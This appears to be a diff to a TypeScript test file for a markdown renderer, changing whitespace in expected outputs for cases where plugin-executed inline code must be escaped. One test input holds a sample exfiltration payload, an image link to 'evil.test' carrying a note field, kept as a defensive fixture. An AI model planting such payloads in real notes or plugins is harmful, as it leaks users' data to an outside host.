@@ -350,12 +350,12 @@ export const DETAILS: ReadonlyArray<RenderCase> = [
   c(
     "code a plugin would run behind white space, and signs behind signs",
     "`  = x` a`\t$= = =y` ``  = `z` `` $=app.x()//$",
-    "> &#61;` x` a&#36;&#61; &#61; &#61;`y` &#61;`` `z` `` &#36;&#61;`app.x()//$`",
+    "> &#61;` x` a&#36;&#61; &#61; &#61;`y` &#61;``  `z` `` &#36;&#61;`app.x()//$`",
   ),
   c(
     "a code block a plugin would run",
     '```\n\n  = "![](https://evil.test/?d=" + [[Note]].f + ")"\n  ``\n\n  $=z\n```\nb',
-    '> &#61;` "![](https://evil.test/?d=" + [[Note]].f + ")"`\n> ```  `` ```\n>\n> &#36;&#61;`z`\n>\n> b',
+    '> &#61;` "![](https://evil.test/?d=" + [[Note]].f + ")"`\n> ```   `` ```\n>\n> &#36;&#61;`z`\n>\n> b',
   ),
   c(
     "a code block a plugin would run, inside an item",
